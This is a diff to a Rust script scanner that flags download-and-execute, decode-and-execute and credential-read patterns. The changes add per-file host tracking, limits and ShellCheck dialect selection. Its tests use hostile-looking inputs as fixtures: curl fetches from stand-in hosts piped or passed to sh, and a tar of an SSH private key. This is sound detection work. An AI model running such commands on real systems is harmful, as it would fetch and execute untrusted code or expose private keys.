@@ -3,6 +3,7 @@
 //! The rules are heuristics on text. A script can hide its function, so a
 //! script without a finding is not proven to be safe.
 
+use std::collections::{BTreeSet, HashMap};
 use std::io::Read as _;
 use std::path::Path;
 
@@ -15,9 +16,14 @@ use super::{ToolCommand, ToolContext, truncate};
 use crate::results::{FileTypeResult, ScriptFinding, ScriptRule, Severity, ShellCheckFinding};
 
 const MAX_SCRIPT_BYTES: u64 = 1024 * 1024;
-const MAX_SCRIPTS: usize = 200;
+const MAX_SCRIPTS: usize = 5000;
 const MAX_SHELLCHECK_FILES: usize = 20;
 const MAX_FINDINGS: usize = 500;
+/// The verdict compares the hosts with the source of the sample. With more than
+/// one entry, a shortened list still shows that there is a different host.
+const MAX_HOSTS: usize = 20;
+/// Dialects that `ShellCheck` accepts.
+const SHELLCHECK_SHELLS: &[&str] = &["sh", "bash", "dash", "ksh"];
 
 const INTERPRETERS: &[&str] = &[
     "sh", "bash", "dash", "ash", "ksh", "zsh", "python", "python3", "perl", "ruby", "node",
@@ -70,12 +76,13 @@ pub fn check(
     let mut scripts = 0;
     let mut shell_scripts = 0;
     for (path, mime, hint) in candidates {
-        if scripts >= MAX_SCRIPTS {
+        if scripts >= MAX_SCRIPTS || context.result.script_findings.len() > MAX_FINDINGS {
+            context.error("scripts", "too many scripts or findings");
             break;
         }
         let name = relative(path, sample, unpack_dir);
-        let text = match read_script(path) {
-            Ok(text) => text,
+        let (text, complete) = match read_script(path) {
+            Ok(script) => script,
             Err(error) => {
                 context.error("scripts", &format!("cannot read {name}: {error}"));
                 continue;
@@ -85,22 +92,44 @@ pub fn check(
             continue;
         };
         scripts += 1;
+        if !complete {
+            context.error("scripts", &format!("{name} is too large for a full check"));
+        }
         context.result.script_findings.extend(find(&text, &name));
         if kind == ScriptKind::Shell && shell_scripts < MAX_SHELLCHECK_FILES {
             shell_scripts += 1;
-            shellcheck(context, path, &name);
+            shellcheck(context, path, &name, shellcheck_dialect(hint, &text));
         }
     }
-    context.result.script_findings.truncate(MAX_FINDINGS);
+    let findings = &mut context.result.script_findings;
+    if findings.len() > MAX_FINDINGS {
+        findings.truncate(MAX_FINDINGS);
+        if !context
+            .result
+            .tool_errors
+            .iter()
+            .any(|error| error.tool == "scripts")
+        {
+            context.error("scripts", "too many findings");
+        }
+    }
     context.result.shellcheck.truncate(MAX_FINDINGS);
 }
 
-fn read_script(path: &Path) -> std::io::Result<String> {
+/// Reads the start of a script. The second value is `false` when there is more.
+fn read_script(path: &Path) -> std::io::Result<(String, bool)> {
     let mut bytes = Vec::new();
-    std::fs::File::open(path)?
-        .take(MAX_SCRIPT_BYTES)
-        .read_to_end(&mut bytes)?;
-    Ok(String::from_utf8_lossy(&bytes).into_owned())
+    let file = std::fs::File::open(path)?;
+    let complete = file.metadata()?.len() <= MAX_SCRIPT_BYTES;
+    file.take(MAX_SCRIPT_BYTES).read_to_end(&mut bytes)?;
+    Ok((String::from_utf8_lossy(&bytes).into_owned(), complete))
+}
+
+/// Shell for `ShellCheck`. A first line with a program has priority, and
+/// `ShellCheck` reads it.
+fn shellcheck_dialect<'a>(hint: Option<&'a str>, text: &str) -> Option<&'a str> {
+    let shell = base_name(hint?);
+    (!text.starts_with("#!") && SHELLCHECK_SHELLS.contains(&shell)).then_some(shell)
 }
 
 fn script_kind(mime: &str, hint: Option<&str>, text: &str) -> Option<ScriptKind> {
@@ -119,12 +148,15 @@ fn script_kind(mime: &str, hint: Option<&str>, text: &str) -> Option<ScriptKind>
     }
 }
 
-fn shellcheck(context: &mut ToolContext<'_>, path: &Path, name: &str) {
-    let command = ToolCommand::new(
+fn shellcheck(context: &mut ToolContext<'_>, path: &Path, name: &str, shell: Option<&str>) {
+    let mut command = ToolCommand::new(
         "shellcheck",
-        &["--norc", "--format", "json1", "--severity", "warning", "--"],
-    )
-    .arg(path);
+        &["--norc", "--format", "json1", "--severity", "warning"],
+    );
+    if let Some(shell) = shell {
+        command = command.arg(format!("--shell={shell}"));
+    }
+    let command = command.arg("--").arg(path);
     // Exit code 1 means that there are findings.
     if let Some(output) = context.run(&command, &[0, 1])
         && let Some(parsed) = parse_json::<ShellCheckOutput>(context, "shellcheck", &output.stdout)
@@ -160,22 +192,21 @@ struct ShellCheckComment {
     message: String,
 }
 
-/// Applies the Zorva script rules.
+/// Applies the Zorva script rules. The result has at most
+/// `MAX_FINDINGS + 1` entries, so the caller can see that there are more.
 fn find(text: &str, path: &str) -> Vec<ScriptFinding> {
     let all_hosts = url_hosts(text);
-    let mut downloads: Vec<(String, Vec<String>)> = Vec::new();
+    // Hosts for each downloaded file. `None` means that a download had no
+    // literal URL. A later download adds hosts and does not remove them,
+    // because the script does not have to run each line.
+    let mut downloads: HashMap<String, Option<BTreeSet<String>>> = HashMap::new();
     let mut findings = Vec::new();
     for (line, statement) in statements(text) {
+        if findings.len() > MAX_FINDINGS {
+            break;
+        }
         let words = words(&statement);
         let is_download = words.iter().any(|word| is_downloader(word));
-        let own_hosts = || {
-            let hosts = url_hosts(&statement);
-            if hosts.is_empty() {
-                all_hosts.clone()
-            } else {
-                hosts
-            }
-        };
         let mut add = |rule, hosts| {
             findings.push(ScriptFinding {
                 rule,
@@ -187,12 +218,21 @@ fn find(text: &str, path: &str) -> Vec<ScriptFinding> {
         };
         let starts_output = starts_output(&statement);
         if is_download && starts_output {
-            add(ScriptRule::DownloadExecute, own_hosts());
-        } else if let Some((_, hosts)) = downloads
-            .iter()
-            .find(|(file, _)| starts_file(&statement, file))
-        {
-            add(ScriptRule::DownloadExecute, hosts.clone());
+            let hosts = url_hosts(&statement);
+            add(
+                ScriptRule::DownloadExecute,
+                if hosts.is_empty() {
+                    all_hosts.clone()
+                } else {
+                    hosts
+                },
+            );
+        } else if let Some(hosts) = started_files(&statement).find_map(|file| downloads.get(file)) {
+            let hosts = hosts.as_ref().map_or_else(
+                || all_hosts.clone(),
+                |hosts| hosts.iter().take(MAX_HOSTS).cloned().collect(),
+            );
+            add(ScriptRule::DownloadExecute, hosts);
         }
         if is_decoder(&statement, &words) && starts_output {
             add(ScriptRule::DecodeExecute, Vec::new());
@@ -204,9 +244,18 @@ fn find(text: &str, path: &str) -> Vec<ScriptFinding> {
             add(ScriptRule::CredentialRead, Vec::new());
         }
         if is_download && let Some(file) = download_target(&words) {
-            downloads.push((file, own_hosts()));
+            let hosts = url_hosts(&statement);
+            let known = downloads
+                .entry(file)
+                .or_insert_with(|| Some(BTreeSet::new()));
+            if hosts.is_empty() {
+                *known = None;
+            } else if let Some(known) = known {
+                known.extend(hosts);
+            }
         }
     }
+    findings.truncate(MAX_FINDINGS + 1);
     findings
 }
 
@@ -310,19 +359,19 @@ fn starts_output(statement: &str) -> bool {
     pipe || substitution || call
 }
 
-/// The statement starts `file` or makes it executable.
-fn starts_file(statement: &str, file: &str) -> bool {
-    pipelines(statement).flatten().any(|command| {
-        let mut arguments = command
+/// Files that the statement starts or makes executable.
+fn started_files(statement: &str) -> impl Iterator<Item = &str> {
+    pipelines(statement).flatten().flat_map(|command| {
+        let name = command_name(command);
+        let has_file_arguments = name
+            .is_some_and(|name| is_interpreter(name) || matches!(name, "chmod" | "source" | "."));
+        let arguments = command
             .split_whitespace()
-            .map(|word| word.trim_matches(['"', '\'']));
-        let Some(name) = command_name(command) else {
-            return false;
-        };
-        name == file
-            || name.strip_prefix("./") == Some(file)
-            || ((is_interpreter(name) || matches!(name, "chmod" | "source" | "."))
-                && arguments.any(|word| word == file || word.strip_prefix("./") == Some(file)))
+            .map(|word| word.trim_matches(['"', '\'']))
+            .filter(move |_| has_file_arguments);
+        name.into_iter()
+            .chain(arguments)
+            .map(|word| word.trim_start_matches("./"))
     })
 }
 
@@ -382,6 +431,7 @@ fn url_hosts(text: &str) -> Vec<String> {
         .collect();
     hosts.sort();
     hosts.dedup();
+    hosts.truncate(MAX_HOSTS);
     hosts
 }
 
@@ -469,6 +519,80 @@ mod tests {
             rules("tar cz ~/.ssh/id_ed25519 > k"),
             [ScriptRule::CredentialRead]
         );
+    }
+
+    #[test]
+    fn a_second_download_to_the_same_file_does_not_hide_the_first_host() {
+        let findings = find(
+            "curl -o x https://bad.example/x\ncurl -o x https://good.example/x\nsh ./x\n",
+            "sample",
+        );
+        assert_eq!(findings.len(), 1);
+        assert_eq!(findings[0].hosts, ["bad.example", "good.example"]);
+    }
+
+    #[test]
+    fn a_large_script_has_bounded_work_and_findings() {
+        use std::fmt::Write as _;
+        let mut text = String::new();
+        for number in 0..4000 {
+            writeln!(text, "curl -o f{number} https://h{number}.example/x").unwrap();
+            writeln!(text, "curl \"$u\" | sh").unwrap();
+        }
+        let started = std::time::Instant::now();
+        let findings = find(&text, "sample");
+        assert!(started.elapsed() < std::time::Duration::from_secs(5));
+        assert!(findings.len() <= MAX_FINDINGS + 1, "{}", findings.len());
+        assert!(findings.iter().all(|finding| finding.hosts.len() <= 20));
+    }
+
+    /// Checks one script with a `ShellCheck` that finds nothing.
+    fn check_script(text: &str, hint: Option<&str>) -> (Vec<ToolCommand>, StaticRunResult) {
+        let dir = TempDir::new();
+        let sample = dir.0.join("sample");
+        std::fs::write(&sample, text).unwrap();
+        let mut runner = FakeRunner::new(|_| Ok(output(0, "{\"comments\":[]}")));
+        let mut context = ToolContext {
+            runner: &mut runner,
+            result: StaticRunResult::default(),
+        };
+        check(&mut context, &sample, None, hint, &[], &dir.0);
+        let result = context.result;
+        (runner.commands, result)
+    }
+
+    #[test]
+    fn rules_that_cannot_check_everything_are_an_error() {
+        let many = "curl https://a.example/x | sh\n".repeat(MAX_FINDINGS + 1);
+        let long = format!(
+            "echo\n{}",
+            "#".repeat(usize::try_from(MAX_SCRIPT_BYTES).unwrap())
+        );
+        for text in [&many, &long] {
+            let (_, result) = check_script(text, Some("sh"));
+            assert!(result.script_findings.len() <= MAX_FINDINGS);
+            assert_eq!(result.tool_errors.len(), 1);
+            assert_eq!(result.tool_errors[0].tool, "scripts");
+        }
+        assert_eq!(check_script("echo\n", Some("sh")).1.tool_errors, []);
+    }
+
+    #[test]
+    fn shellcheck_gets_the_known_shell_of_a_script_without_a_first_line() {
+        for (text, hint, shell) in [
+            ("echo\n", "bash", Some("--shell=bash")),
+            ("echo\n", "/bin/sh", Some("--shell=sh")),
+            ("echo\n", "zsh", None),
+            ("#!/bin/sh\necho\n", "bash", None),
+        ] {
+            let (commands, _) = check_script(text, Some(hint));
+            let argument = commands[0]
+                .args
+                .iter()
+                .filter_map(|argument| argument.to_str())
+                .find(|argument| argument.starts_with("--shell"));
+            assert_eq!(argument, shell, "{text} {hint}");
+        }
     }
 
     #[test]
